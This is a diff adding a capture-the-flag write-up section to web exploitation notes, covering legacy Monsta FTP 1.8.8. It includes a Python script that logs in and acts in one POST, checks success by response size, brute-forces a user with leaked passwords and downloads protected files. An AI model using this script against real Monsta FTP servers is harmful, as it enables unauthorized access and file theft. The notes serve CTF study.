@@ -68,6 +68,7 @@ Long-form exploit notes that were moved out of `SKILL.md` so the main skill can 
 - [CSP Bypass via link prefetch (Boston Key Party 2016)](#csp-bypass-via-link-prefetch-boston-key-party-2016)
 - [XML Injection via X-Forwarded-For Header (Pwn2Win 2016)](#xml-injection-via-x-forwarded-for-header-pwn2win-2016)
 - [Base64 Decode Leniency and Parameter Override for Signature Bypass (BCTF 2016)](#base64-decode-leniency-and-parameter-override-for-signature-bypass-bctf-2016)
+- [Monsta FTP 1.8.8: Combo Login POST + Anonymous FTP Read (ASEAN CTF 2026)](#monsta-ftp-188-combo-login-post--anonymous-ftp-read-asean-ctf-2026)
 - [Common Flag Locations](#common-flag-locations)
 
 ## Reconnaissance
@@ -476,6 +477,33 @@ Server builds XML from headers without escaping. Inject `</ip><admin>true</admin
 ## Base64 Decode Leniency and Parameter Override for Signature Bypass (BCTF 2016)
 
 `b64decode()` silently ignores non-base64 chars. Append `&price=0` after signature -- b64decode strips it, but parameter parser processes it (last value wins). See [auth-infra.md](auth-infra.md#base64-decode-leniency-and-parameter-override-for-signature-bypass-bctf-2016).
+
+## Monsta FTP 1.8.8: Combo Login POST + Anonymous FTP Read (ASEAN CTF 2026)
+
+**Pattern:** Legacy Monsta FTP (1.8.8) handles login and FTP action in the same POST to `?lang=en_us.php`: send `login=1`, `ftp_user`, `ftp_pass`, `interface=adv`, `login_save=1`, `ftpAction=openFolder`, `openFolder=~`. Failed auth returns a small page containing `Session Ended`; success returns a larger UI page and lists the folder. `anonymous:anonymous` lists the anonymous FTP share. Download by POSTing the same credential fields (without `ftpAction`) to `?dl=<urlencoded path>`; paths use `~` as root and URL-encoded slashes (`~%2Felena_vance%2Fbackup_passwords.txt`).
+
+```python
+import requests
+BASE = "http://target:10070/"
+s = requests.Session(); s.get(BASE)
+
+def login(user, pw, folder="~"):
+    form = {"login": "1", "ftp_user": user, "ftp_pass": pw, "interface": "adv",
+            "login_save": "1", "ftpAction": "openFolder", "openFolder": folder}
+    return s.post(BASE + "?lang=en_us.php", data=form)
+
+def ok(r):
+    return b"Session Ended" not in r.content and len(r.content) > 1000
+
+def download(user, pw, path):
+    form = {"login": "1", "ftp_user": user, "ftp_pass": pw,
+            "interface": "adv", "login_save": "1"}
+    return s.post(BASE + "?dl=" + path, data=form).content
+```
+
+**What it unlocks:** anonymous listing -> leaked password list / studio notes -> brute a real user by replaying `login()` with candidates and checking `ok()` -> download the protected PDF. In the challenge the PDF was text-in-PDF-stream (ASCII85 + Flate) with `SYS_CODE: 12-21-18-...` (Caesar shift 6 -> "FOLLOW THE EVIL NUM"); selecting track numbers with even popcount and mapping hex codes to chars gave the flag. See [encodings-advanced.md](../ctf-misc/encodings-advanced.md#evil-numbers-even-popcount-index-selection-asean-ctf-2026) for the decode steps.
+
+**Key insight:** The login form and file operations share the same endpoint, so a single forged POST authenticates *and* performs the action. Determine success/failure by body markers/length, not status codes (all are 200). Check the page's JS for valid `ftpAction` values.
 
 ## Common Flag Locations
 
